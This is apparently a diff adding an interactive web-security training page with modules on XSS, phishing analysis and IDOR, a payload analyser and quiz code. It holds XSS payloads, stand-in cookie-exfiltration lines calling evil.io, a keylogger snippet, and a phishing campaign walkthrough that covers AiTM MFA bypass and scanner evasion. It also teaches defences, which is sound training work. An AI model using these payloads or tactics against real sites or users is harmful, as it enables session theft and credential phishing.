+              <div class="term-bar"><span class="tdot r"></span><span class="tdot y"></span><span class="tdot g"></span><span class="tlab">bypass_vectors.txt</span></div>
+              <div class="term-body">
+                <div><span class="td"># img onerror — no script tag</span></div>
+                <div><span class="tg">&lt;img src=x onerror=alert(1)&gt;</span></div>
+                <div><span class="td"># svg onload</span></div>
+                <div><span class="tg">&lt;svg onload=alert(1)&gt;</span></div>
+                <div><span class="td"># attribute injection</span></div>
+                <div><span class="tg">" onmouseover="alert(1)</span></div>
+                <div><span class="td"># case variation bypass</span></div>
+                <div><span class="tg">&lt;ScRiPt&gt;alert(1)&lt;/ScRiPt&gt;</span></div>
+                <div><span class="td"># details ontoggle (no interaction)</span></div>
+                <div><span class="tg">&lt;details open ontoggle=alert(1)&gt;</span></div>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="xrow" onclick="toggleScenario(this)">
+          <div class="xrow-head">
+            <div style="display:flex;align-items:center;gap:.625rem"><span class="badge br">Impact</span> Beyond alert()</div>
+            <span class="xarrow">▾</span>
+          </div>
+          <div class="xrow-body">
+            <div class="term" style="margin-top:.75rem">
+              <div class="term-bar"><span class="tdot r"></span><span class="tdot y"></span><span class="tdot g"></span><span class="tlab">impact_payloads.js</span></div>
+              <div class="term-body">
+                <div><span class="td"># Session hijack</span></div>
+                <div><span class="tg">fetch('//evil.io/log?c='+document.cookie)</span></div>
+                <div><span class="td"># Keylogger</span></div>
+                <div><span class="tg">document.onkeypress=e=&gt;fetch('/k?v='+e.key)</span></div>
+                <div><span class="td"># DOM redirect to phishing clone</span></div>
+                <div><span class="tg">location.href='https://evil-bank.io'</span></div>
+                <div><span class="td"># Steal localStorage token</span></div>
+                <div><span class="tg">fetch('/t?v='+localStorage.getItem('token'))</span></div>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="xrow" onclick="toggleScenario(this)">
+          <div class="xrow-head">
+            <div style="display:flex;align-items:center;gap:.625rem"><span class="badge bb">Defense</span> What actually stops XSS</div>
+            <span class="xarrow">▾</span>
+          </div>
+          <div class="xrow-body" style="padding-top:.75rem">
+            <ul class="ck">
+              <li><span class="ci tg">✓</span><span>Output encoding — convert &lt; &gt; to HTML entities before render</span></li>
+              <li><span class="ci tg">✓</span><span>CSP with nonce-based script-src — blocks all injected inline scripts</span></li>
+              <li><span class="ci tg">✓</span><span>HttpOnly cookie flag — JS cannot read session tokens even if XSS fires</span></li>
+              <li><span class="ci tg">✓</span><span>Use <code>textContent</code> not <code>innerHTML</code> when inserting user data into DOM</span></li>
+              <li><span class="ci tg">✓</span><span>WAF as secondary layer only — not a primary XSS defense</span></li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- DOM Visualizer -->
+  <div class="card mb-lg">
+    <div class="card-head">
+      <div class="card-title">innerHTML vs textContent — DOM Mutation Visualizer</div>
+      <span class="badge bb">Interactive</span>
+    </div>
+    <div class="card-body">
+      <div class="g2">
+        <div>
+          <label class="field-label">Paste a payload — compare rendering modes:</label>
+          <textarea class="sandbox-input" id="domInput" placeholder="&lt;b&gt;Hello&lt;/b&gt; or &lt;img src=x onerror=alert('DOM XSS!')&gt;" style="min-height:64px"></textarea>
+          <div class="btn-row">
+            <button class="btn btn-danger" onclick="renderUnsafe()">Render Unsafe (innerHTML)</button>
+            <button class="btn btn-primary" onclick="renderSafe()">Render Safe (textContent)</button>
+          </div>
+        </div>
+        <div>
+          <label class="field-label">Rendered output:</label>
+          <div class="output" id="domOutput" style="min-height:80px"><span style="color:var(--text3)">Paste a payload and click a button...</span></div>
+          <div class="tip"><b>TIP</b>&nbsp; innerHTML parses and executes tags. textContent treats everything as plain text — the most impactful single DOM XSS fix.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- CSP Deep Dive -->
+  <div class="card">
+    <div class="card-head">
+      <div class="card-title">Content Security Policy — Directive Reference</div>
+      <span class="badge bb">Defense Layer</span>
+    </div>
+    <div class="card-body">
+      <div class="term mb">
+        <div class="term-bar"><span class="tdot r"></span><span class="tdot y"></span><span class="tdot g"></span><span class="tlab">response_headers.http</span></div>
+        <div class="term-body">
+          <span class="td">Content-Security-Policy: </span><span class="tg">default-src 'self'</span><span class="td">; </span><span class="tb">script-src 'nonce-r4nd0m'</span><span class="td">; </span><span class="ta">img-src *</span><span class="td">; </span><span class="tr">object-src 'none'</span>
+        </div>
+      </div>
+      <div class="csp-row" style="border-bottom:1px solid var(--border2);margin-bottom:.4rem">
+        <div style="font-family:var(--mono);font-size:9px;letter-spacing:.12em;text-transform:uppercase;color:var(--text3)">Directive</div>
+        <div style="font-family:var(--mono);font-size:9px;letter-spacing:.12em;text-transform:uppercase;color:var(--text3)">What it controls</div>
+        <div style="font-family:var(--mono);font-size:9px;letter-spacing:.12em;text-transform:uppercase;color:var(--text3)">XSS Impact</div>
+      </div>
+      <div class="csp-row"><div class="csp-dir">default-src 'self'</div><div class="csp-desc">Fallback for all resource types not explicitly defined</div><span class="badge bg">High</span></div>
+      <div class="csp-row"><div class="csp-dir">script-src 'nonce-xyz'</div><div class="csp-desc">Only scripts with matching nonce execute — blocks all injected inline scripts</div><span class="badge bg">Critical</span></div>
+      <div class="csp-row"><div class="csp-dir">script-src 'unsafe-inline'</div><div class="csp-desc">Allows inline scripts — completely defeats XSS protection. Never use.</div><span class="badge br">Defeats CSP</span></div>
+      <div class="csp-row"><div class="csp-dir">script-src 'unsafe-eval'</div><div class="csp-desc">Allows eval(), setTimeout(string). Required by some legacy frameworks.</div><span class="badge br">High Risk</span></div>
+      <div class="csp-row"><div class="csp-dir">object-src 'none'</div><div class="csp-desc">Blocks plugin execution. Always set — no modern app needs plugins.</div><span class="badge bg">Required</span></div>
+      <div class="csp-row"><div class="csp-dir">base-uri 'self'</div><div class="csp-desc">Prevents base tag injection redirecting relative URLs to attacker origin</div><span class="badge ba">Medium</span></div>
+      <div class="csp-row"><div class="csp-dir">report-uri /csp-log</div><div class="csp-desc">Sends violation reports — use report-only mode first to detect breakage</div><span class="badge bb">Detect</span></div>
+      <div class="note" style="margin-top:1rem"><b>NOTE</b>&nbsp; CSP with <code>unsafe-inline</code> is security theater. Nonce-based CSP (fresh crypto nonce per request) is the only correct approach for apps that need inline scripts.</div>
+    </div>
+  </div>
+
+</div>
+</div>
+
+<!-- ═══════════════════ PAGE 2 — PHISHING ═══════════════════ -->
+<div class="page" id="page-phishing">
+<div class="container">
+
+  <div class="sh">
+    <div class="sh-rail" style="background:linear-gradient(180deg,var(--amber) 0%,transparent 100%)"></div>
+    <div>
+      <div class="sh-tag" style="color:var(--amber)">Module 02</div>
+      <div class="sh-title">Phishing Analysis</div>
+      <div class="sh-desc">Email header forensics, domain spoofing, and the full attacker campaign chain from OSINT to credential harvest.</div>
+    </div>
+  </div>
+
+  <div class="g-asym mb-lg">
+    <div class="card">
+      <div class="card-head">
+        <div class="card-title">Email Header Forensics</div>
+        <span class="badge br">Analysis</span>
+      </div>
+      <div class="card-body">
+        <div class="term">
+          <div class="term-bar"><span class="tdot r"></span><span class="tdot y"></span><span class="tdot g"></span><span class="tlab">phish_sample.eml</span></div>
+          <div class="term-body">
+            <div><span class="td">From: </span><span class="tr">"PayPal Security" &lt;security@paypa1.com&gt;</span></div>
+            <div><span class="td">To: </span><span class="tw">victim@company.com</span></div>
+            <div><span class="td">Reply-To: </span><span class="tr">harvester@evil-domain.ru</span></div>
+            <div><span class="td">Subject: </span><span class="ta">Urgent: Your Account Has Been Suspended</span></div>
+            <div><span class="td">Received: </span><span class="tw">from mail.cheaphost.xyz (EHLO)</span></div>
+            <div><span class="td">X-Originating-IP: </span><span class="tr">185.220.101.47</span></div>
+            <div><span class="td">X-Mailer: </span><span class="ta">PHPMailer 6.1.6</span></div>
+            <div><span class="td">DKIM: </span><span class="tr">FAIL</span><span class="td"> &nbsp;SPF: </span><span class="tr">FAIL</span><span class="td"> &nbsp;DMARC: </span><span class="tr">FAIL</span></div>
+            <div><span class="td">Body link: </span><span class="tr">https://paypa1-security-verify.xyz/login</span></div>
+          </div>
+        </div>
+        <div style="margin-top:1rem">
+          <div class="phi red"><span class="phi-icon">✗</span>Domain typosquat: paypa<u>1</u>.com uses digit 1, not letter l</div>
+          <div class="phi red"><span class="phi-icon">✗</span>Reply-To hijacks responses — goes to harvester inbox, not sender</div>
+          <div class="phi red"><span class="phi-icon">✗</span>DKIM/SPF/DMARC all fail — cryptographically NOT PayPal</div>
+          <div class="phi red"><span class="phi-icon">✗</span>Sent 3:14am UTC — low analyst coverage timing</div>
+          <div class="phi red"><span class="phi-icon">✗</span>PHPMailer fingerprint — common in cheap phishing kits</div>
+          <div class="phi red"><span class="phi-icon">✗</span>185.220.101.x — known Tor exit node range</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="card-head">
+        <div class="card-title">Domain Spoof Detector</div>
+        <span class="badge ba">Interactive</span>
+      </div>
+      <div class="card-body">
+        <label class="field-label">Enter suspicious domain:</label>
+        <input type="text" class="sandbox-input sinput" id="domainInput" placeholder="paypa1-security-verify.xyz">
+        <div class="btn-row">
+          <button class="btn btn-primary" onclick="analyzeDomain()">Analyze</button>
+          <button class="btn btn-ghost" onclick="loadDomainExample()">Load Example</button>
+        </div>
+        <div class="output" id="domainOutput"><span style="color:var(--text3)">Domain analysis appears here</span></div>
+        <div class="note">Real analysis needs WHOIS, cert transparency (crt.sh), and IP reputation APIs. This simulates the detection logic.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Browser Comparison -->
+  <div class="card mb-lg">
+    <div class="card-head">
+      <div class="card-title">Legitimate vs. Phishing Clone — Visual Analysis</div>
+      <span class="badge bb">Training</span>
+    </div>
+    <div class="card-body">
+      <div class="g2">
+        <div>
+          <div style="font-family:var(--mono);font-size:9px;letter-spacing:.12em;text-transform:uppercase;color:var(--text3);margin-bottom:.5rem">Legitimate Site</div>
+          <div class="browser">
+            <div class="browser-bar">
+              <div class="b-dots"><div class="b-dot" style="background:#ff5f57"></div><div class="b-dot" style="background:#febc2e"></div><div class="b-dot" style="background:#28c840"></div></div>
+              <div class="url-bar"><span style="color:var(--accent);font-size:10px">&#128274;</span><span style="color:var(--accent)">paypal.com</span><span style="color:var(--text3)">/myaccount/</span></div>
+            </div>
+            <div class="b-content">
+              <div style="font-size:12px;color:var(--text2);margin-bottom:1rem">PayPal — Secure Login</div>
+              <div style="background:var(--surface2);border:1px solid var(--border);border-radius:6px;padding:1rem">
+                <div style="font-size:11px;color:var(--text3);margin-bottom:.3rem">Email</div>
+                <div style="background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:4px;padding:.45rem;color:var(--text2);font-family:var(--mono);font-size:11px;margin-bottom:.625rem">user@email.com</div>
+                <div style="font-size:11px;color:var(--text3);margin-bottom:.3rem">Password</div>
+                <div style="background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:4px;padding:.45rem;color:var(--text3);font-family:var(--mono);font-size:11px;margin-bottom:.875rem">••••••••</div>
+                <button style="background:#0070ba;color:#fff;border:none;border-radius:4px;padding:.45rem 1rem;font-size:11px;width:100%;cursor:pointer;font-family:var(--sans);font-weight:600">Log In</button>
+              </div>
+              <div class="phi green" style="margin-top:.75rem;margin-bottom:0"><span>✓</span>paypal.com — registered 1999, EV cert</div>
+            </div>
+          </div>
+        </div>
+        <div>
+          <div style="font-family:var(--mono);font-size:9px;letter-spacing:.12em;text-transform:uppercase;color:var(--red);margin-bottom:.5rem">Phishing Clone</div>
+          <div class="browser" style="border-color:rgba(240,64,96,.3)">
+            <div class="browser-bar">
+              <div class="b-dots"><div class="b-dot" style="background:#ff5f57"></div><div class="b-dot" style="background:#febc2e"></div><div class="b-dot" style="background:#28c840"></div></div>
+              <div class="url-bar" style="border-color:rgba(240,64,96,.3)"><span style="color:var(--red);font-size:10px">&#128274;</span><span style="color:var(--red)">paypa<u>1</u>-security-verify.xyz</span></div>
+            </div>
+            <div class="b-content">
+              <div style="font-size:12px;color:var(--text2);margin-bottom:1rem">PayPal — Secure Login</div>
+              <div style="background:var(--surface2);border:1px solid var(--border);border-radius:6px;padding:1rem">
+                <div style="font-size:11px;color:var(--text3);margin-bottom:.3rem">Email</div>
+                <div style="background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:4px;padding:.45rem;color:var(--text2);font-family:var(--mono);font-size:11px;margin-bottom:.625rem">user@email.com</div>
+                <div style="font-size:11px;color:var(--text3);margin-bottom:.3rem">Password</div>
+                <div style="background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:4px;padding:.45rem;color:var(--text3);font-family:var(--mono);font-size:11px;margin-bottom:.875rem">••••••••</div>
+                <button style="background:#0070ba;color:#fff;border:none;border-radius:4px;padding:.45rem 1rem;font-size:11px;width:100%;cursor:pointer;font-family:var(--sans);font-weight:600">Log In</button>
+              </div>
+              <div class="phi red" style="margin-top:.75rem;margin-bottom:.3rem"><span>✗</span>Digit "1" replaces letter "l" — paypa<u>1</u></div>
+              <div class="phi amber" style="margin-bottom:0"><span>⚠</span>HTTPS padlock present — doesn't mean safe</div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Campaign Anatomy -->
+  <div class="card mb-lg">
+    <div class="card-head">
+      <div class="card-title">Phishing Campaign Anatomy — Full Attack Chain</div>
+      <span class="badge br">Offensive Lifecycle</span>
+    </div>
+    <div class="card-body">
+      <div class="cphase open" onclick="togglePhase(this)">
+        <div class="cph-head"><div class="cph-title"><span class="badge bg">Phase 1</span>OSINT &amp; Targeting</div><span class="xarrow">▾</span></div>
+        <div class="cph-body">Attacker collects target intel before sending a single email. LinkedIn harvests employee names, roles, email patterns. Hunter.io confirms the format (first.last@company.com). GitHub leaks internal tooling names. Company blog reveals the CEO name for BEC impersonation. The more specific the recon, the higher the click rate. Tools: <strong style="color:var(--amber)">theHarvester, Maltego, Hunter.io, Shodan, LinkedIn Sales Navigator</strong>.</div>
+      </div>
+      <div class="cphase" onclick="togglePhase(this)">
+        <div class="cph-head"><div class="cph-title"><span class="badge ba">Phase 2</span>Infrastructure Setup</div><span class="xarrow">▾</span></div>
+        <div class="cph-body">Attacker registers typosquat domain via privacy registrar. Spins up VPS, configures sending MTA. Let's Encrypt provides free TLS so the padlock appears. Credential harvester deployed — Evilginx2 (reverse proxy), Modlishka, or a PHP kit. Landing page cloned from real site via HTTrack or wget. Domain aged 2–4 weeks before use.</div>
+      </div>
+      <div class="cphase" onclick="togglePhase(this)">
+        <div class="cph-head"><div class="cph-title"><span class="badge br">Phase 3</span>Lure Crafting</div><span class="xarrow">▾</span></div>
+        <div class="cph-body">Email body triggers urgency or fear: account suspension, unauthorized access, invoice attached, DocuSign request, IT password expiry. Spear phishing upgrades this with target's name, manager's name, or recent company event. HTML email with tracking pixel to confirm delivery. Attachment often a .html file (avoids AV scanning) that renders a local fake login page.</div>
+      </div>
+      <div class="cphase" onclick="togglePhase(this)">
+        <div class="cph-head"><div class="cph-title"><span class="badge bb">Phase 4</span>Delivery &amp; Evasion</div><span class="xarrow">▾</span></div>
+        <div class="cph-body">Emails sent in batches to avoid spam rate triggers. Rotating IPs. Redirector chains (bit.ly → CDN → phishing page) bypass URL scanners. Page TTL 48 hours — then 404 — making sandboxed detonation fail. Geo-filtering: only serves target country IPs, shows 404 to known security vendor ranges.</div>
+      </div>
+      <div class="cphase" onclick="togglePhase(this)">
+        <div class="cph-head"><div class="cph-title"><span class="badge bp">Phase 5</span>Credential Harvest &amp; ATO</div><span class="xarrow">▾</span></div>
+        <div class="cph-body">Victim enters credentials on cloned page. Evilginx2 reverse proxy sits between victim and real site — forwarding requests in real time and stealing the post-MFA session cookie. This defeats TOTP-based MFA entirely. Stolen sessions loaded into Cookie Editor + Burp for immediate account takeover. Credentials also sold or used for lateral movement.</div>
+      </div>
+      <div class="cphase" onclick="togglePhase(this)">
+        <div class="cph-head"><div class="cph-title"><span class="badge bg">Phase 6</span>Detection &amp; Response</div><span class="xarrow">▾</span></div>
+        <div class="cph-body">Blue team: monitor crt.sh certificate transparency logs for typosquat registrations. DMARC enforcement (p=reject) prevents your domain being spoofed. FIDO2/passkeys bind sessions to the legitimate origin — defeats Evilginx2 completely. Phishing-resistant MFA is the single most effective control against modern phishing kits.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Attack Vectors -->
+  <div class="g3 stagger">
+    <div class="glass-card"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag green">Vector 01</div><div class="gc-title">Email Phishing</div><div class="gc-body">Mass volume, low personalization. Caught by DMARC enforcement and secure email gateways. Click rate ~3–5%.</div></div></div>
+    <div class="glass-card danger"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag red">Vector 02</div><div class="gc-title">Spear Phishing</div><div class="gc-body">OSINT-targeted with victim's name and role. Click rate 30–50%. Responsible for most successful enterprise breaches.</div></div></div>
+    <div class="glass-card warning"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag amber">Vector 03</div><div class="gc-title">Smishing / Vishing</div><div class="gc-body">SMS or voice. Bypasses email filters entirely. Victims less suspicious of phone-based urgency lures.</div></div></div>
+    <div class="glass-card info"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag blue">Vector 04</div><div class="gc-title">AiTM Reverse Proxy</div><div class="gc-body">Evilginx2 / Modlishka sit between victim and real site. Captures post-MFA session cookie. Defeats TOTP completely.</div></div></div>
+    <div class="glass-card"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag green">Vector 05</div><div class="gc-title">BEC</div><div class="gc-body">Impersonates exec or vendor. Requests wire transfer or credential reset. No malware. FBI's #1 cybercrime by dollar loss.</div></div></div>
+    <div class="glass-card purple"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag purple">Vector 06</div><div class="gc-title">XSS + Phishing Hybrid</div><div class="gc-body">Stored XSS on a trusted site injects a fake login overlay. Real URL in address bar — defeats URL-based suspicion.</div></div></div>
+  </div>
+
+</div>
+</div>
+
+<!-- ═══════════════════ PAGE 3 — IDOR ═══════════════════ -->
+<div class="page" id="page-idor">
+<div class="container">
+
+  <div class="sh">
+    <div class="sh-rail" style="background:linear-gradient(180deg,var(--blue) 0%,transparent 100%)"></div>
+    <div>
+      <div class="sh-tag" style="color:var(--blue)">Module 03</div>
+      <div class="sh-title">Insecure Direct Object Reference</div>
+      <div class="sh-desc">Exploit missing authorization checks by manipulating object identifiers. The server gives you what you ask for — without checking if you own it.</div>
+    </div>
+  </div>
+
+  <div class="g-asym-r mb-lg">
+    <div class="card">
+      <div class="card-head">
+        <div class="card-title">Vulnerable vs. Secure Code</div>
+      </div>
+      <div class="card-body">
+        <div class="term">
+          <div class="term-bar"><span class="tdot r"></span><span class="tdot y"></span><span class="tdot g"></span><span class="tlab">invoice_api.py</span></div>
+          <div class="term-body">
+            <div><span class="tr"># VULNERABLE — trusts user-supplied ID</span></div>
+            <div><span class="tg">@app.route('/invoice/&lt;int:inv_id&gt;')</span></div>
+            <div><span class="tg">def get_invoice(inv_id):</span></div>
+            <div>&nbsp;&nbsp;<span class="tb">inv = db.query(Invoice).get(inv_id)</span></div>
+            <div>&nbsp;&nbsp;<span class="tb">return jsonify(inv)</span><span class="tr"> # No owner check!</span></div>
+            <br>
+            <div><span class="tg"># SECURE — verify ownership</span></div>
+            <div><span class="tg">def get_invoice(inv_id):</span></div>
+            <div>&nbsp;&nbsp;<span class="tb">inv = db.query(Invoice).get(inv_id)</span></div>
+            <div>&nbsp;&nbsp;<span class="ta">if inv.user_id != current_user.id:</span></div>
+            <div>&nbsp;&nbsp;&nbsp;&nbsp;<span class="tr">abort(403)  # Forbidden</span></div>
+            <div>&nbsp;&nbsp;<span class="tb">return jsonify(inv)</span></div>
+          </div>
+        </div>
+        <ul class="ck" style="margin-top:1rem">
+          <li><span class="ci tr">✗</span><span>Server trusts user-supplied ID without verifying ownership</span></li>
+          <li><span class="ci tr">✗</span><span>Sequential integers make enumeration trivial via Burp Intruder</span></li>
+          <li><span class="ci tg">✓</span><span>Fix: always check <code>object.owner_id == session.user_id</code> server-side</span></li>
+          <li><span class="ci tg">✓</span><span>Use UUIDs to prevent automated enumeration</span></li>
+          <li><span class="ci tg">✓</span><span>Indirect reference maps — never expose internal IDs to the client</span></li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="card-head">
+        <div class="card-title">IDOR Request Simulator</div>
+        <span class="badge br">Interactive</span>
+      </div>
+      <div class="card-body">
+        <div style="font-family:var(--mono);font-size:11px;color:var(--text2);margin-bottom:.75rem">Authenticated as: <span style="color:var(--accent)">user_id = 1042</span></div>
+        <div class="idor-req">
+          <div><span class="tg">GET</span> <span class="tw">/api/v1/invoice/</span><span class="idor-id" id="idorId" onclick="incrementIDOR()">1042</span> <span class="td">HTTP/1.1</span></div>
+          <div><span class="td">Host: </span><span class="tw">billing.company.com</span></div>
+          <div><span class="td">Authorization: </span><span class="tw">Bearer eyJhbGci...</span></div>
+          <div><span class="td">Cookie: </span><span class="tw">session=a3f9b...</span></div>
+        </div>
+        <div class="tip"><b>TIP</b>&nbsp; Click the red ID to increment it — this is exactly what a manual IDOR test looks like. Burp Intruder automates this across hundreds of IDs.</div>
+        <div class="output" id="idorOutput"><span style="color:var(--text3)">Server response appears here</span></div>
+        <div class="btn-row">
+          <button class="btn btn-danger" onclick="bruteIDOR()">Simulate Intruder Sweep</button>
+          <button class="btn btn-ghost" onclick="resetIDOR()">Reset</button>
+        </div>
+        <div class="output" id="idorSweep" style="display:none;margin-top:.75rem;max-height:180px;overflow-y:auto;margin-top:.625rem"></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- IDOR in the Wild -->
+  <div class="card mb-lg">
+    <div class="card-head"><div class="card-title">IDOR Patterns in Real Applications</div></div>
+    <div class="card-body">
+      <table class="dt">
+        <thead><tr><th>Endpoint</th><th>Vulnerable Parameter</th><th>Data Exposed</th><th>Severity</th></tr></thead>
+        <tbody>
+          <tr class="hl"><td><code>/api/user/profile?id=1042</code></td><td>id — integer, sequential</td><td>PII: name, email, address of any user</td><td><span class="badge br">Critical</span></td></tr>
+          <tr><td><code>/download/invoice/5531.pdf</code></td><td>filename — predictable</td><td>Financial records of all customers</td><td><span class="badge br">Critical</span></td></tr>
+          <tr><td><code>/api/messages?thread=882</code></td><td>thread — integer</td><td>Private DMs between other users</td><td><span class="badge br">High</span></td></tr>
+          <tr class="hl"><td><code>/reset?token=user_1042</code></td><td>token — predictable pattern</td><td>Account takeover via forged reset</td><td><span class="badge br">Critical</span></td></tr>
+          <tr><td><code>/api/order/77821/status</code></td><td>order_id — integer</td><td>Order details, shipping address</td><td><span class="badge ba">Medium</span></td></tr>
+          <tr class="hl"><td><code>/admin/user?edit=1</code></td><td>edit — admin user ID</td><td>Modify admin account / privilege escalation</td><td><span class="badge br">Critical</span></td></tr>
+          <tr><td><code>/export?report_id=44</code></td><td>report_id — integer</td><td>Other org's analytics / business data</td><td><span class="badge br">High</span></td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <div class="g3 stagger">
+    <div class="glass-card"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag green">Pattern 01</div><div class="gc-title">URL Path IDOR</div><div class="gc-body">ID in the URL path. Most visible, easiest to spot. Increment the numeric segment manually or with Intruder.</div><div class="gc-code">/api/orders/<span style="color:var(--red)">1042</span>/receipt</div></div></div>
+    <div class="glass-card warning"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag amber">Pattern 02</div><div class="gc-title">Parameter / Body IDOR</div><div class="gc-body">ID in query string or POST body. Common in AJAX calls. Requires intercepting traffic with Burp Suite proxy.</div><div class="gc-code">POST /update<br>{"user_id": <span style="color:var(--red)">1042</span>}</div></div></div>
+    <div class="glass-card danger"><div class="accent-rail"></div><div class="glass-card-body"><div class="gc-tag red">Pattern 03</div><div class="gc-title">Hidden / Encoded IDOR</div><div class="gc-body">ID buried in cookies, JWT payload, or base64-encoded params. Decode first, then test. Often in legacy enterprise apps.</div><div class="gc-code">Cookie: user=<span style="color:var(--red)">base64(id=1042)</span></div></div></div>
+  </div>
+
+</div>
+</div>
+
+<!-- ═══════════════════ PAGE 4 — CHALLENGE ═══════════════════ -->
+<div class="page" id="page-quiz">
+<div class="container">
+
+  <div class="sh">
+    <div class="sh-rail" style="background:linear-gradient(180deg,var(--purple) 0%,transparent 100%)"></div>
+    <div>
+      <div class="sh-tag" style="color:var(--purple)">Module 04</div>
+      <div class="sh-title">Knowledge Challenge</div>
+      <div class="sh-desc">10 questions across XSS, phishing, and IDOR. Every answer includes a full explanation — right or wrong.</div>
+    </div>
+  </div>
+
+  <div id="quizContainer"></div>
+
+  <div class="card" id="scorePanel" style="display:none;margin-top:1.5rem">
+    <div class="card-head"><div class="card-title">Session Complete</div></div>
+    <div class="card-body">
+      <div style="font-family:var(--sans);font-size:40px;font-weight:800;letter-spacing:-.04em;color:var(--accent);margin-bottom:.4rem;line-height:1" id="finalScore">0 / 10</div>
+      <div class="sbar-wrap" style="margin-bottom:1.25rem"><div class="sbar" id="finalBar" style="width:0%"></div></div>
+      <div id="finalVerdict" style="color:var(--text2);font-size:14px;line-height:1.7;margin-bottom:1.5rem"></div>
+      <div class="btn-row">
+        <button class="btn btn-primary" onclick="resetQuiz()">Retake Quiz</button>
+        <button class="btn btn-ghost" onclick="switchTab('xss',document.querySelector('.nav-tab'))">Back to XSS</button>
+      </div>
+    </div>
+  </div>
+
+</div>
+</div>
+
+<script>
+// ─── TAB SWITCHING ───
+function switchTab(name, el) {
+  document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+  document.querySelectorAll('.nav-tab').forEach(t => t.classList.remove('active'));
+  document.getElementById('page-' + name).classList.add('active');
+  el.classList.add('active');
+}
+
+// ─── TOGGLE HELPERS ───
+function toggleScenario(el) { el.classList.toggle('expanded'); }
+function togglePhase(el) { el.classList.toggle('expanded'); }
+
+// ─── XSS SANDBOX ───
+let xssRunCount = 0;
+const xssExamples = [
+  '<script>alert(1)<\/script>',
+  '<img src=x onerror=alert(document.cookie)>',
+  '" onmouseover="alert(1)',
+  '<svg onload=alert("SVG onload vector")>',
+  '<ScRiPt>alert("case bypass")<\/ScRiPt>',
+  '<details open ontoggle=alert(1)>',
+  "javascript:fetch('//evil.io?c='+document.cookie)",
+  '<body onresize=alert(1)>',
+  '"><script>alert(String.fromCharCode(88,83,83))<\/script>'
+];
+let xssIdx = 0;
+
+function loadXSSExample() {
+  document.getElementById('xssInput').value = xssExamples[xssIdx % xssExamples.length];
+  xssIdx++;
+}
+
+function clearXSS() {
+  document.getElementById('xssInput').value = '';
+  document.getElementById('xssOutput').innerHTML = '<div style="color:var(--text3)">Analysis result will appear here</span>';
+  document.getElementById('xssOutput').className = 'output';
+}
+
+function analyzeXSS() {
+  const input = document.getElementById('xssInput').value.trim();
+  const out = document.getElementById('xssOutput');
+  if (!input) { out.innerHTML = '<span style="color:var(--text-faint)">Enter a payload first.</span>'; return; }
+
+  const lower = input.toLowerCase();
+  let vector, risk, explanation, impact;
+
+  if (lower.includes('document.cookie') && (lower.includes('fetch') || lower.includes('xmlhttp'))) {
+    vector = 'Active Cookie Exfiltration'; risk = 'critical';
+    explanation = 'This payload actively exfiltrates the victim\'s session cookie to an external server. If fired in a stored XSS context, every visitor\'s session is stolen silently.';
+    impact = 'Complete account takeover. Attacker authenticates as victim with no password needed. HttpOnly is the only cookie-level defense.';
+  } else if (lower.includes('onerror') || lower.includes('onload') || lower.includes('onmouseover') || lower.includes('ontoggle') || lower.includes('onresize')) {
+    vector = 'Event Handler Injection'; risk = 'high';
+    explanation = 'Bypasses script-tag-specific WAF rules. Event attributes execute JS without a <script> tag. The img onerror is extremely reliable — fires automatically when the invalid src fails.';
+    impact = 'Same execution context as page JS. Full access to DOM, cookies, localStorage, and ability to make authenticated requests.';
+  } else if (lower.includes('<script') && lower.includes('alert')) {
+    vector = 'Classic Script Tag Injection'; risk = 'high';
+    explanation = 'Basic XSS vector. Often blocked by WAFs and CSP, but if it fires, output encoding is completely absent. Useful as first probe — move to event handlers if this is blocked.';
+    impact = 'alert() proves execution. Swap with document.cookie exfil or keylogger for real impact demonstration.';
+  } else if (lower.startsWith('javascript:')) {
+    vector = 'JavaScript URI Injection'; risk = 'medium';
+    explanation = 'Executes in anchor href context when clicked. Blocked by most modern CSPs. Still viable in older apps that insert user URLs into link hrefs without sanitization.';
+    impact = 'Requires user interaction (click). Less dangerous than automatic-firing vectors.';
+  } else if (lower.includes('fromcharcode') || lower.includes('unescape') || lower.includes('atob(')) {
+    vector = 'Obfuscated / Encoded Payload'; risk = 'high';
+    explanation = 'Encoding bypass attempt. fromCharCode, atob(), and unescape() decode to executable JS at runtime, evading signature-based WAF rules that look for literal strings like "alert".';
+    impact = 'WAF evasion + full execution context. If decoded payload exfils cookies or performs DOM manipulation, impact is identical to unobfuscated payloads.';
+  } else if (lower.includes('<script')) {
+    vector = 'Script Tag (No Clear Payload)'; risk = 'medium';
+    explanation = 'Script tag present but payload unclear. Could be testing tag injection or early stage of a split/polymorphic payload.';
+    impact = 'Context-dependent. Needs a JS statement inside to be dangerous. Fuzz further with Burp or ZAP.';
+  } else {
+    vector = 'Non-Standard / Unknown Vector'; risk = 'low';
+    explanation = 'Not a recognized XSS pattern. Could be partial payload, encoding, or context-specific injection. Test in target context — sandbox analysis has limits.';
+    impact = 'Unknown without target context. Test in Burp repeater against the actual injection point.';
+  }
+
+  const badges = { critical:'br', high:'br', medium:'ba', low:'bb' };
+  const labels = { critical:'CRITICAL', high:'HIGH RISK', medium:'MEDIUM', low:'LOW RISK' };
+  out.className = 'output ' + (risk === 'low' || risk === 'medium' ? 'info' : 'bad');
+  out.innerHTML = `
